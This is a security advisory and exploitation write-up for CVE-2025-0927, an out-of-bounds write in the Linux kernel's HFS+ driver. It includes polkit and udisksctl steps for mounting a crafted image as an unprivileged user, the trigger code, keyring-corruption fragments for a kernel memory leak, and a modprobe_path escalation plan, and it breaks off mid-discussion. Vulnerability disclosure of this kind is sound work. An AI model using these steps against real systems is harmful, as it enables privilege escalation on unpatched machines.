@@ -1,0 +1,2909 @@
+# SSD Advisory – Linux kernel hfsplus slab-out-of-bounds Write
+
+- [March 18, 2025](https://ssd-disclosure.com/2025/03/18/)
+- [SSD Secure Disclosure technical team](https://ssd-disclosure.com/author/ssd-secure-disclosure-technical-team/)
+- [Vulnerability publication](https://ssd-disclosure.com/category/vulnerability-publication/)
+
+##### **Summary**
+
+This advisory describes an out-of-bounds write vulnerability in the Linux kernel that achieves local privilege escalation on Ubuntu 22.04 for active user sessions.
+
+##### **Credit**
+
+An independent security researcher working with SSD Secure Disclosure.
+
+##### **Vendor Response**
+
+Ubuntu has released the following advisory and fix: <https://ubuntu.com/security/CVE-2025-0927>
+
+##### **Affected Versions**
+
+- Linux Kernel, up to 6.12.0
+- Ubuntu 22.04 with Linux Kernel 6.5.0-18-generic
+
+##### CVE
+
+CVE-2025-0927
+
+##### Technical Analysis
+
+This a vulnerability in the HFS+ driver of the Linux kernel. Interestingly, the vulnerability has always been present in the kernel tree since the initial git repository build `1da177` in 2005, that is, since Linux-2.6.12-rc2.
+
+HFS+ had been the primary [Mac OS X](https://en.wikipedia.org/wiki/Mac_OS_X) file system until it was replaced with the [Apple File System](https://en.wikipedia.org/wiki/Apple_File_System) (APFS), released with [macOS High Sierra](https://en.wikipedia.org/wiki/MacOS_High_Sierra) in 2017. It is based on B-tree data structures and is [well documented](https://developer.apple.com/library/archive/technotes/tn/tn1150.html). The vulnerability itself is a buffer overflow in B-tree node processing. Under certain circumstances, the function `hfs_bnode_read_key` found in `fs/hfsplus/bnode.c` is used to populate an in-kernel buffer from the filesystem, and the function itself does not check for boundary conditions regarding the size of the key.
+
+``` cpp
+void hfs_bnode_read_key(struct hfs_bnode *node, void *key, int off)
+{
+    struct hfs_btree *tree;
+    int key_len;
+
+    tree = node->tree;
+    if (node->type == HFS_NODE_LEAF ||
+        tree->attributes & HFS_TREE_VARIDXKEYS ||
+        node->tree->cnid == HFSPLUS_ATTR_CNID)
+        key_len = hfs_bnode_read_u16(node, off) + 2;
+    else
+        key_len = tree->max_key_len + 2;
+
+    hfs_bnode_read(node, key, off, key_len);
+
+}
+```
+
+Our understanding is that the authors must have assumed that this function was called only in contexts where it had been verified for B-tree records that the corresponding keys stored within those had reasonable length values. In particular, `hfs_bnode_find` enforces constraints on records that ensure that the key sizes are within the entry sizes, moreover when manipulating records within B-tree nodes, the code in `hfs_brec_insert` calls into `__hfs_brec_find` to determine the appropriate index, and this function is a logarithmic search that **does** impose sanity checks on each record it encounters via `hfs_brec_keylen`:
+
+``` cpp
+/* Get the length of the key from a keyed record */
+u16 hfs_brec_keylen(struct hfs_bnode *node, u16 rec)
+{
+    u16 retval, recoff;
+
+    if (node->type != HFS_NODE_INDEX && node->type != HFS_NODE_LEAF)
+        return 0;
+
+    if ((node->type == HFS_NODE_INDEX) &&
+       !(node->tree->attributes & HFS_TREE_VARIDXKEYS) &&
+       (node->tree->cnid != HFSPLUS_ATTR_CNID)) {
+        retval = node->tree->max_key_len + 2;
+    } else {
+        recoff = hfs_bnode_read_u16(node,
+            node->tree->node_size - (rec + 1) * 2);
+        if (!recoff)
+            return 0;
+        if (recoff > node->tree->node_size - 2) {
+            pr_err("recoff %d too large\n", recoff);
+            return 0;
+        }
+
+        retval = hfs_bnode_read_u16(node, recoff) + 2;
+        if (retval > node->tree->max_key_len + 2) {
+            pr_err("keylen %d too large\n",
+                retval);
+            retval = 0;
+        }
+    }
+    return retval;
+}
+```
+
+This code looks like it has some integer overflow issues, but the calling context correctly handles the cases. The B-tree header can define its own `max_key_len` value per the specification, but in practice in this driver, `hfs_btree_open` enforces that each file’s maximum key size strictly equals to constant values known at compilation time:
+
+``` cpp
+    case HFSPLUS_ATTR_CNID:
+        if (tree->max_key_len != HFSPLUS_ATTR_KEYLEN - sizeof(u16)) {
+            pr_err("invalid attributes max_key_len %d\n",
+                tree->max_key_len);
+            goto fail_page;
+        }
+```
+
+``` cpp
+/* HFS+ attributes tree key */
+struct hfsplus_attr_key {
+    __be16 key_len;
+    __be16 pad;
+    hfsplus_cnid cnid;
+    __be32 start_block;
+    struct hfsplus_attr_unistr key_name;
+} __packed;
+
+#define HFSPLUS_ATTR_KEYLEN    sizeof(struct hfsplus_attr_key)
+```
+
+When manipulating nodes, the extracted keys are stored in generic kmalloc caches corresponding to this per-B-tree fixed size in `bfind.c`:
+
+``` cpp
+int hfs_find_init(struct hfs_btree *tree, struct hfs_find_data *fd)
+{
+    void *ptr;
+
+    fd->tree = tree;
+    fd->bnode = NULL;
+    ptr = kmalloc(tree->max_key_len * 2 + 4, GFP_KERNEL);
+    if (!ptr)
+        return -ENOMEM;
+    fd->search_key = ptr;
+    fd->key = ptr + tree->max_key_len + 2;
+    hfs_dbg(BNODE_REFS, "find_init: %d (%p)\n",
+        tree->cnid, __builtin_return_address(0));
+    mutex_lock_nested(&tree->tree_lock,
+            hfsplus_btree_lock_class(tree));
+    return 0;
+}
+```
+
+For the attribute tree, this results in a `max_key_len` of `0x10a` and an allocation of `0x218` bytes.
+
+However, the invariant is not maintained for all calling contexts of `hfs_bnode_read_key`, resulting in the vulnerability.
+
+The specification allows B-trees to set much larger nodes than the default `0x2000` size, up to `0x8000`, allowing for large records and keys accordingly.
+
+Crucially, the function `hfs_brec_find` does contain a logic flaw :
+
+``` cpp
+/* Traverse a B*Tree from the root to a leaf finding best fit to key */
+/* Return allocated copy of node found, set recnum to best record */
+int hfs_brec_find(struct hfs_find_data * fd, search_strategy_t do_key_compare) {
+    struct hfs_btree * tree;
+    struct hfs_bnode * bnode;
+    u32 nidx, parent;
+    __be32 data;
+    int height, res;
+
+    tree = fd -> tree;
+    if (fd -> bnode)
+      hfs_bnode_put(fd -> bnode);
+    fd -> bnode = NULL;
+    nidx = tree -> root;
+    if (!nidx)
+      return -ENOENT;
+    height = tree -> depth;
+
+    [..]
+    for (;;) {
+      [..]
+      // Go through records - the writeup author's comment
+      __hfs_brec_find(bnode, fd, do_key_compare);
+
+    }
+```
+
+In case the B-tree that we are working in does not specify a root node, e.g. is it null pointer, the code stops and return **-ENOENT.**
+
+In the calling context of `hfsplus_create_attr` this is not a terminating condition, the code proceeds by trying to insert into the first place it can:
+
+``` cpp
+err = hfs_brec_find(&fd, hfs_find_rec_by_key);
+if (err != -ENOENT) {
+    if (!err)
+        err = -EEXIST;
+    goto failed_create_attr;
+}
+
+err = hfs_brec_insert(&fd, entry_ptr, entry_size);
+if (err)
+    goto failed_create_attr;
+```
+
+Note, however, that in this case that the `__hfs_brec_find` function is not run for any of the records that we established above was meant to also carry out the boundary checks on key sizes.
+
+The insertion code `hfs_brec_insert` on the other hand, does call directly into the vulnerable `hfs_bnode_read_key`:
+
+``` cpp
+/*
+ * update parent key if we inserted a key
+ * at the start of the node and it is not the new node
+ */
+
+if (!rec && new_node != node) {
+  hfs_bnode_read_key(node, fd -> search_key, data_off + size);
+  hfs_brec_update_parent(fd);
+}
+```
+
+For this operation to trigger, one only has to insert a new record with a key that is less than in B-tree key ordering than the first record of that particular node and the buffer overflow will be triggered. Meanwhile, the root node of the attribute B-tree is also attacker-controlled, allowing one to set it to null.
+
+It is interesting to note that the driver along with many of the block device drivers was fuzzed before, relatively [extensively](https://dl.acm.org/doi/pdf/10.1145/3391202), but this particular state has not been reproduced yet via fuzzers apparently, even though it is a fairly straightforward bug when manually analyzing the codebase.
+
+##### Exploitability
+
+First of all, it should be obvious to the attentive reader by now that in order to trigger these conditions and eventually the vulnerability, an attacker has to be able to mount a specially crafted filesystem.
+
+This has been historically restricted to processes with the `CAP_SYS_ADMIN` capability. Since the introduction of namespaces, the kernel community has [investigated](https://lwn.net/Articles/652468/) restricting the trust the system has to place in underlying filesystems to make mounts more permissive. Finding a way was deemed to be an overly hard problem in general, however, there is an exception for filesystems that, via the `FS_USERNS_MOUNT` flag, identify themselves as being safe for use within user namespaces.
+
+It has also been [said](https://lwn.net/Articles/652472/) during discussion of the proposal that:
+
+```
+> Figuring out how to make semantics safe is what we are talking about.
+> 
+> Once we sort out the semantics we can look at the handful of filesystems
+> like fuse where the extra attack surface is not a concern.
+> 
+> With that said desktop environments have for a long time been
+> automatically mounting whichever filesystem you place in your computer,
+> so in practice what this is really about is trying to align the kernel
+> with how people use filesystems.
+
+The key difference is that desktops only do this when you physically
+plug in a device. With unprivileged mounts, a hostile attacker
+doesn't need physical access to the machine to exploit lurking
+kernel filesystem bugs. i.e. they can just use loopback mounts, and
+they can keep mounting corrupted images until they find something
+that works.
+```
+
+So far these discussions were somewhat theoretical – to my knowledge, nobody has demonstrated a feasible attack scenario with malformed filesystems until this very writeup.
+
+So, for the record, the Linux kernel in general only allows mounts for those with CAP_SYS_ADMIN, however, **it is true that desktop and even server environments allow regular non-privileged users to mount and automount filesystems**.
+
+In particular, both the latest Ubuntu Desktop and Server versions come with default polkit rules that allow users with an *active* local session to create loop devices and mount a range of block filesystems commonly found on USB flash drives with **udisks2**. Inspecting `/usr/share/polkit-1/actions/org.freedesktop.UDisks2.policy` shows:
+
+``` xml
+<action id="org.freedesktop.udisks2.filesystem-mount">
+    <description>Mount a filesystem</description>
+    [..]
+     <defaults>
+      <allow_any>auth_admin</allow_any>
+      <allow_inactive>auth_admin</allow_inactive>
+      <allow_active>yes</allow_active>
+    </defaults>
+ </action>
+```
+
+``` xml
+<action id="org.freedesktop.udisks2.loop-setup">
+    <description>Manage loop devices</description>
+    [..]
+    <defaults>
+      <allow_any>auth_admin</allow_any>
+      <allow_inactive>auth_admin</allow_inactive>
+      <!-- NOTE: this is not a DoS because we are using /dev/loop-control -->
+      <allow_active>yes</allow_active>
+    </defaults>
+  </action>
+```
+
+That is, not only can active **normal (low-privileged) users** mount filesystems, **but they can set up loop devices as well** based on local files something like this using `udisksctl`:
+
+```
+DEVICE=$(udisksctl loop-setup -f malformed.raw | grep -o '/dev/loop[0-9]*')`
+udisksctl mount -b "$DEVICE"
+```
+
+For a user with `allow_active` set to “yes” the followings are true:
+
+1.  **Active Session**: The user must be logged in and actively interacting with the system (e.g., local desktop session or terminal).
+2.  **No Authentication**: The user can perform the action without needing to authenticate (no password or privilege escalation required).
+
+Although this is a design decision to the best of my understanding to make user experience more comfortable, for the purposes of discussing the exploitation detail, I’ll refer to this capability as a **“mount oracle\*”**, emphasizing that this is the result of distro userspace configurations that practically bypasses the CAP_SYS_ADMIN restrictions that the kernel itself would impose on normal users.
+
+**the oracle terminology is used throughout in theoretical computer science to investigate complexity classes where you mathematically allow them to magically access computational capabilities that they don’t generally have. I feel like there is a strong enough analogy here to abuse this word. *
+
+##### Exploitation strategy
+
+Now that we established that for practical purposes we can mount specially crafted files of our choice and HFS+ filesystems are supported by Ubuntu and many other systems, the only exercise left is to craft an actual exploit for it.
+
+The OOB write gives us plenty of control and a strong primitive to start with. As discussed above, the buffer overflow enables us to overwrite a buffer allocated in the `kmalloc-1k` generic slab cache by data of our choice with a size that is also of our choosing up to 16 bits. Well, the exact size is limited by the node size, but this still means that we can overwrite a buffer of 1024 bytes with up to almost `0x8000` bytes.
+
+In the past, many slab UAF and OOB exploits abused the `msg_msg` structure for both kernel infoleaks and execution control, as it is a nice elastic structure that is easy to control from userspace, behaves well under exploitation scenarios, and it can span multiple kmalloc cache sizes. Since the introduction of [kmalloc-cg-*](https://github.com/torvalds/linux/commit/494c1dfe855ec1f70f89552fce5eadf4a1717552) caches, vulnerable object allocations will only land in the same slab cache if allocation flags match.
+
+In case of msg_msg and other useful objects for heap sprays, the kernel started allocating them with [GFP_KERNEL_ACCOUNT](https://elixir.bootlin.com/linux/v6.5/C/ident/GFP_KERNEL_ACCOUNT), so our simple `GFP_KERNEL` allocation would land in an isolated slab cache, different from all those with the account flag. Moreover, since 6.6, the `RANDOM_KMALLOC_CACHES` configuration option hardens things even further by actually using this as a security measure as it [introduces](https://sam4k.com/exploring-linux-random-kmalloc-caches/#introducing-random-kmalloc-caches) \*multiple\* generic slab caches for each size (named `kmalloc-rnd-01-32`, `kmalloc-rnd-02-32` etc.).
+
+When an object allocated via `kmalloc()` it is allocated to one of these 16 caches “randomly” and the exact one depends call site for the `kmalloc()` and a per-boot seed. Even more recently in 6.11, inspired by the success of `msg_msg` based exploits, a patch by Kees Cook [attempted to kill](https://github.com/torvalds/linux/commit/734bbc1c97ea7e46e0e53b087de16c87c03bd65f) these attacks by introducing a separate set of kmalloc buckets via the kmem_buckets API, specifically for `msg_msg`.
+
+For most practical purposes, exploiting this vulnerability would be fairly easy for Ubuntu 22.04 sporting the 5.15 LTS kernel using techniques that others have extensively written about earlier. At the time of the research, 22.04 HWE is on 6.5, so I selected that as the target.
+
+We won’t go super deep into the internals of the SLUB allocator, as there is a lot of material available online. Andrey Konovalov’s recent [talk at the Linux Security Summit](https://www.youtube.com/watch?v=2hYzxsWeNcE&ab_channel=TheLinuxFoundation) is an excellent introduction to the topic. Still, we will try to make things relatively self-contained.
+
+Basically, our goal is to get hold of a bunch of dynamically allocated objects in kernel space that we have some control over, use our write primitive to corrupt fields of them, use this capability to leak some kernel addressess to defeat [KASLR](https://lwn.net/Articles/569635/) and then use some more memory corruption to somehow achieve local privilege escalation.
+
+As distros like Ubuntu enable a bunch of hardening configuration options, we will assume these to be turned on in particular: `RANDOMIZE_BASE`, `SLAB_FREELIST_HARDENED`, `SLAB_FREELIST_RANDOM`. SMEP, SMAP and KPTI can be also assumed to be present and turned on.
+
+One option that Ubuntu does not set is `CONFIG_STATIC_USERMODEHELPER`, that allows for possibilities of an attacker overwriting the `modprobe_path` variable in kernel space via some arbitrary write primitive, end [escalating privileges trivially using some simple execve calls](https://sam4k.com/like-techniques-modprobe_path/).
+
+##### First steps
+
+So at this point, our draft strategy looks something like this:
+
+- Craft a malformed filesystem that is able to trigger the primitive
+- Use our ‘*mount oracle*‘ to mount the filesystem as a normal user
+- Spray some useful objects into kmalloc-1k
+- Trigger the out-of-bounds write primitive to corrupt those objects and leak KASLR base
+- Correct for the address of `modprobe_path` using the KASLR leak
+- Turn the primitive into some arbitrary write capability
+- Overwrite `modprobe_path`
+- ???
+- Profit.
+
+Let’s start with the first step.
+
+Crafting a well-formed hfsplus filesystem is relatively easy using `mkfs.hfsplus`. According to the specs, we are expecting a volume structured like this.
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/image-20241017225408783.png)
+
+All the structures are well documented in the technical note, and [fs/hfsplus/hfsplus_raw.h](https://github.com/torvalds/linux/blob/master/fs/hfsplus/hfsplus_raw.h) contains all of the relevant definitions that hfsplus uses on the block level. Although there were some tricks we investigated with abusing the volume to map file extents back to hfs+ control “metadata” to make the exploit prettier, we realized that at that point, it would be too convoluted to have any pedagogical/writeup value, we won’t be dealing with any of the stuff that actually handles how data within files get stored on the file system. For the sake of this discussion, there are only a handful of important facts of HFS+ systems:
+
+- The catalog file stores the directory and file structure on the volume. That is, when you run `ls`, the stuff that is listed will be based on that.
+- The attributes file stores and maps all the extended attributes to files and directories. Whenever you call [setxattr](https://man7.org/linux/man-pages/man2/setxattr.2.html), you expect things to happen there.
+- Both of these are just good old B-tree data structures.
+- Not so surprisingly, extended attribute B-tree records are keyed according to their extended attribute names.
+
+So, going for a `mkfs` to create a 128M hfsplus volume will result in a volume header like this:
+
+```
+00000400: 482b 0004 8000 0100 3130 2e30 0000 0000  H+......10.0....
+00000410: e330 03d6 e330 03d6 0000 0000 e330 03d6  .0...0.......0..
+00000420: 0000 0000 0000 0000 0000 1000 0000 8000  ................
+00000430: 0000 7cfd 0000 1702 0001 0000 0001 0000  ..|.............
+00000440: 0000 0010 0000 0000 0000 0000 0000 0001  ................
+00000450: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00000460: 0000 0000 0000 0000 d809 6a4c 2408 d81f  ..........jL$...
+00000470: 0000 0000 0000 1000 0000 1000 0000 0001  ................
+00000480: 0000 0001 0000 0001 0000 0000 0000 0000  ................
+00000490: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000004a0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000004b0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000004c0: 0000 0000 0010 0000 0010 0000 0000 0100  ................
+000004d0: 0000 0002 0000 0100 0000 0000 0000 0000  ................
+000004e0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000004f0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00000500: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00000510: 0000 0000 0010 0000 0010 0000 0000 0100  ................
+00000520: 0000 *0c02* 0000 0100 0000 0000 0000 0000  ................
+00000530: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00000540: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00000550: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00000560: 0000 0000 0010 0000 0010 0000 0000 0100  ................
+00000570: 0000 *0102* 0000 0100 0000 0000 0000 0000  ................
+00000580: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00000590: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000005a0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000005b0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000005c0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+000005d0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+```
+
+After cross referencing it with the `hfsplus_vh` struct in header files and consulting `struct hfsplus_extent`, it should be obvious that:
+
+- The catalog file is located at `0xc02000`
+- The attribute file is located at `0x102000`
+
+Both of these are B-trees, so seeking to these addresses, we are presented with header nodes and B-tree headers inside them.
+
+All nodes in the tree are either header nodes, index nodes, map nodes or leaf nodes and they have this structure no matter what:
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/image-20241017233628756.png)
+
+Now, we won’t be concerned about the catalog file too much either. Given our vulnerability, there are only a few requirements to trigger our primitive:
+
+- The attribute B-tree’s root must be a null pointer (to bypass checks in `__hfs_brec_find`)
+- There has to be a valid file on the filesystem with world-write permissions that we can set attributes on (this comes from the catalog)
+- Whatever extended attribute we are setting, it has to trigger `hfs_bnode_read_key`, meaning that the file should have a bunch of extended attributes already, and the one we are inserting has to have a lower key than those so the code considers it for inserting it as the first record in the node
+
+Oh, and for meaningful results, our key length should be more than 1024 to do something useful in kmalloc-1k overflows, but that’s trivial.
+
+To achieve this, one can mount the fresh hfs+ filesystem just created with mkfs. In the exploit, we just touch a file `/hacked_node` and add a few user extended attributes on it. Namely, we can add `user.one`, `user.two`, `user.three` and `user.four` with some dummy value as extended attributes.
+
+Umounting and checking how it looks like in binary, we just have to seek to the attribute file offset that we found above at `0x102000`.
+
+```
+00102000: 0000 0000 0000 0000 0100 0003 0000 0000  ................
+00102010: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00102020: 2000 010a 0000 0080 0000 007f 0000 0010   ...............
+```
+
+The `0x2000` at `0x102020` means that nodes are of that size, an since this is a header node, we have to seek `0x2000` forward to find the first node holding actually funky data.
+
+```
+00104000: 0000 0000 0000 0000 ff01 0004 0000 001e  ................
+00104010: 0000 0000 0010 0000 0000 0009 0075 0073  .............u.s
+00104020: 0065 0072 002e 0066 006f 0075 0072 0000  .e.r...f.o.u.r..
+00104030: 0010 0000 0000 0000 0000 0000 0005 6475  ..............du
+00104040: 6d6d 7900 001c 0000 0000 0010 0000 0000  mmy.............
+00104050: 0008 0075 0073 0065 0072 002e 006f 006e  ...u.s.e.r...o.n
+00104060: 0065 0000 0010 0000 0000 0000 0000 0000  .e..............
+00104070: 0005 6475 6d6d 7900 0020 0000 0000 0010  ..dummy.. ......
+00104080: 0000 0000 000a 0075 0073 0065 0072 002e  .......u.s.e.r..
+00104090: 0074 0068 0072 0065 0065 0000 0010 0000  .t.h.r.e.e......
+001040a0: 0000 0000 0000 0000 0005 6475 6d6d 7900  ..........dummy.
+001040b0: 001c 0000 0000 0010 0000 0000 0008 0075  ...............u
+001040c0: 0073 0065 0072 002e 0074 0077 006f 0000  .s.e.r...t.w.o..
+001040d0: 0010 0000 0000 0000 0000 0000 0005 6475  ..............du
+001040e0: 6d6d 7900 0000 0000 0000 0000 0000 0000  mmy.............
+001040f0: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00104100: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00104110: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+00104120: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+```
+
+We don’t know about you, but for me, that `0x1e` at `0x10400e` looks like a byte that’s screaming for being overwritten by attacker-controlled data. Once we overwrite it, the vulnerable function will just pile up whatever junk is in the filesystem and `memcpy()` it over that kmalloc-1k slab we have in memory.
+
+How do we overwrite it? Write-these-bytes-to-this-file. After that we just mount the file with our oracle, and then perform a `setxattr` with an attribute with the lowest lexicographic ordering in the node, and that will result in memory corruption in kernel space.
+
+```
+char *attr_value = "dummy";
+int result = setxattr("/tmp/mnt0/hacked_node", "user.1", attr_value, strlen(attr_value), 0);
+
+if (result != 0)
+    do_error_exit("setxattr attempt on vuln fs");
+```
+
+We are finished with the first part.
+
+##### KASLR leak
+
+Now that we can corrupt and mount a filesystem and trigger our uncontrolled write primitive, it is time to chose some target objects. Luckily, it is a [well known](https://etenal.me/archives/1825) trick to spray a bunch of `struct user_key_payload`‘s into your target cache and overwrite those. Now, on 6.5, these are still in generic kmalloc caches:
+
+```
+    upayload = kmalloc(sizeof(*upayload) + datalen, GFP_KERNEL);
+```
+
+The tool of the trade is then to kick off a bunch of keys using keyctl() with data that makes them sit in kmalloc-1k, then trigger our primitive and overwrite datalen:
+
+```
+struct user_key_payload {
+  struct rcu_head rcu; /* RCU destructor */
+  unsigned short datalen; /* length of this data */
+  char data[] __aligned(__alignof__(u64)); /* actual data */
+};
+```
+
+Kindergarten stuff really. All it takes is to overwrite our `0x400` slab slot by s`izeof(struct rcu_head)` and `sizeof(unsigned short)` and hope for the best. In the exploit code this corresponds to:
+
+```
+void hack_hfs_keyring(unsigned char * hfs_buffer, size_t len, uint64_t dummy) {
+    /* Let's check some basic information about our volume */
+    parse_volume(hfs_buffer, len);
+
+    /* First, we hack the attribute B-tree a little bit */
+    resize_nodes(hfs_buffer, len);
+
+    /* Remove root */
+    remove_root(hfs_buffer, len);
+
+    /* Corrupt key length */
+    corrupt_key_len(hfs_buffer, len, 0x418 - 2);
+
+    uint8_t payload[24] = {
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0xff, 0xff, 0x53, 0x53, 0x53, 0x53, 0x53, 0x53
+    };
+
+    uint16_t payload_len = sizeof(payload);
+
+    /* Write kmalloc-1k payload */
+    write_payload(hfs_buffer, len, payload, payload_len);
+}
+```
+
+The sole purpose of this code is to corrupt a single key, and overwrite its datalen with `0xffff`, which would be a pretty comfortable out-of-bounds read.
+
+If our kernel mode mambojambo was successful, we can actually check for that condition in userspace:
+
+```
+uint64_t get_keyring_leak(key_serial_t * id_buffer, uint32_t id_buffer_size)`
+{
+    uint8_t buffer[USHRT_MAX] = {0};
+    int32_t keylen;
+
+    printf("[+] Checking sprayed keys for corruption\n");
+    for (uint32_t i = 0; i < id_buffer_size; i++) {
+
+        keylen = keyctl(KEYCTL_READ, id_buffer[i], (long)buffer, USHRT_MAX, 0);
+
+        if (keylen < 0)
+            continue;
+
+        if (keylen > 1024) {
+            printf("[+] Found corrupted key, triggering infoleak\n");
+            return parse_leak(buffer, keylen);
+        }
+    }
+    return 0;
+}
+```
+
+Reading on the key via the appropriate system call at this point actually results in a very nice dump of 65k of kernel memory.
+
+That’s all fascinating, but in order to defeat KASLR, a random kernel memory dump won’t suffice. We need some function pointers at addresses we can calculate. Well, easier said than done.
+
+Apart from a few academic papers that actually tried to systematically [investigate all the slab allocated elastic objects](https://dl.acm.org/doi/10.1145/3372297.3423353) with nice interfaces, there isn’t too much information out there on the definitive guide to heap spraying. It is hard to do justice to the subject in general and for practical exploitation, one is always working with a specific kernel build directly. The tool of the trade is either using [pahole](https://linux.die.net/man/1/pahole) to hunt for nice structures in the Linux kernel, but that tool is completely static and it has absolutely no understanding of userspace taintability, so another approach is to create a Linux kernel database for CodeQL queries and refine your search for the target with some smart filtering:
+
+```
+/**
+ * @name Find interesting objects for kernel heap exploitation
+ * @id cpp/kernel-interesting-objects
+ * @description Finds interesting objects for kernel heap exploitation
+ * @kind problem
+ * @precision low
+ * @tags security kernel
+ * @problem.severity error
+ */
+
+import cpp
+
+class FlexibleArrayMember extends Field {
+  FlexibleArrayMember() {
+    exists(Struct s |
+      this = s.getCanonicalMember(max(int j | s.getCanonicalMember(j) instanceof Field | j))
+    ) and
+    this.getUnspecifiedType() instanceof ArrayType and
+    (
+      this.getUnspecifiedType().(ArrayType).getArraySize() <= 1 or
+      not this.getUnspecifiedType().(ArrayType).hasArraySize()
+    )
+  }
+}
+
+class KmallocCall extends FunctionCall {
+  KmallocCall() { this.getTarget().hasName(["kmalloc", "kzalloc", "kvmalloc"]) }
+
+  Expr getSizeArg() { result = this.getArgument(0) }
+
+  string getFlag() {
+    result =
+      concat(Expr flag |
+        flag = this.getArgument(1).getAChild*() and flag.getValueText().matches("%GFP%")
+      |
+        flag.getValueText(), "|"
+      )
+  }
+
+  string getSize() {
+    if this.getSizeArg().isConstant()
+    then result = this.getSizeArg().getValue()
+    else result = "unknown"
+  }
+
+  Type sizeofParam(Expr e) {
+    result = e.(SizeofExprOperator).getExprOperand().getFullyConverted().getType()
+    or
+    result = e.(SizeofTypeOperator).getTypeOperand()
+  }
+
+  Struct getStruct() {
+    exists(Expr sof |
+      this.getSizeArg().getAChild*() = sof and
+      this.sizeofParam(sof) = result
+    )
+  }
+
+  string isFlexible() {
+    this.getSize() = "unknown" and
+    this.getStruct().getAField() instanceof FlexibleArrayMember and
+    result = "true"
+    or
+    not this.getSize() = "unknown" and
+    not this.getStruct().getAField() instanceof FlexibleArrayMember and
+    result = "false"
+  }
+}
+
+from KmallocCall kfc, Struct s
+where
+  s = kfc.getStruct() and
+  not kfc.getSizeArg().isAffectedByMacro()
+select kfc.getLocation(), kfc, s, s.getLocation(), s.getSize(), kfc.getFlag(), kfc.getSize(),
+  kfc.getArgument(0), kfc.isFlexible()
+```
+
+And the last resort, Chuck [Norris approach](https://api.chucknorris.io/jokes/etd9c1v9smqxo2xonfm2lq) of mine is to actually give up on all those static analysis methods and actually set breakpoints in gdb.
+
+After all, it is not that hard to intercept all `kmalloc()` calls and filter for allocations that end up in our generic kmalloc-1k slab cache.
+
+The results? **Disappointing.**
+
+##### Cross-cache overread
+
+Again, we would love to work in kmalloc-1k all the way, but it turns out that there are only a handful of elastic objects we can spray there on 6.5, and for our KASLR bypass, we actually need an object that has some references to pointers that we can use to do arithmetic on based on our kernel build to recover the random offset that was added in the beginning.
+
+Maybe I overlooked something, but based on resources from the kernel CTF community, the best candidate object I found was tty_struct. Here’s a summary from `smallkirby/kernelpwn`:
+
+| name | cache size | usage |
+|----|----|----|
+| [`tty_struct`](https://github.com/smallkirby/kernelpwn/blob/master/structs.md#tty_struct) | kmalloc-1024 | kbase leak, RIP hijack |
+| [`tty_fle_private`](https://github.com/smallkirby/kernelpwn/blob/master/structs.md#tty_file_private) | kmalloc-32 | kheap leak |
+| [`poll_list, pollfd`](https://github.com/smallkirby/kernelpwn/blob/master/structs.md#poll_list) | kmalloc-32 ~ 1024 | kheap leak, arbitrary address free |
+| [`user_key_payload`](https://github.com/smallkirby/kernelpwn/blob/master/structs.md#user_key_payload) | kmalloc-32 ~ 1024 | arbitrary value write |
+| [`setxattr`](https://github.com/smallkirby/kernelpwn/blob/master/structs.md#_setxattr) | kmalloc-32 ~ 1024 | arbitrary value write |
+| [`seq_operations`](https://github.com/smallkirby/kernelpwn/blob/master/structs.md#seq_operations) | kmalloc-32 | kbase leak, RIP hijack |
+| [`subprocess_info`](https://github.com/smallkirby/kernelpwn/blob/master/structs.md#subprocess_info) | kmalloc-128 | kbase leak, RIP hijack |
+
+The bad news, though, is that `tty_struct` is allocated with the accounting flag on:
+
+``` cpp
+/**
+ * alloc_tty_struct - allocate a new tty
+ * @driver: driver which will handle the returned tty
+ * @idx: minor of the tty
+ *
+ * This subroutine allocates and initializes a tty structure.
+ *
+ * Locking: none - @tty in question is not exposed at this point
+ */
+struct tty_struct * alloc_tty_struct(struct tty_driver * driver, int idx) {
+    struct tty_struct * tty;
+    tty = kzalloc(sizeof( * tty), GFP_KERNEL_ACCOUNT);
+    if (!tty) return NULL;
+```
+
+This means that it is allocated in kmalloc-cg-1k and not in kmalloc-1k. Simple as that.
+
+This is the point where it would have made sense to look for more options that enables staying within the normal kmalloc-1k.
+
+Still, given all the hardening measures that are already present in Ubuntu 24.04 already shipping hardened kernel 6.8, it makes a lot of sense to actually face the inevitable: modern slab UAF and OOB exploits *will probably have to rely on cross-cache attacks for better or worse from now on.* An probably some even more sophisticated attacks if [those get killed as well](https://lwn.net/Articles/944647/). (Don’t take me wrong, that’s excellent news for security, but here we are taking an offensive security approach and a hacker mindset.)
+
+We think the attentive reader knows where this is going, we are going to **“simply”** cross-cache into kmalloc-cg-1k as an exercise and reuse all the nice properties of tty_struct for kaslr leak and profit.
+
+##### Cross-cache what
+
+So long story short, no ones likes cross-cache attacks, because they are difficult, they have a reputation for being unreliable (*although, interestingly, if you follow references to citations where this is claimed, you won’t find any definite statistics)*.
+
+There aren’t that many kernel developers with a firm understanding of them, maybe only those folks who have the time and resources to write kernel CTFs for fun. One systematic study recently [published](https://www.usenix.org/system/files/usenixsecurity24-maar-slubstick.pdf) attempts to come up with a universal approach for turning very weak memory corruption primitives into practical cross-cache attacks, but for kmalloc-1k, we couldn’t really reproduce their results unfortunately.
+
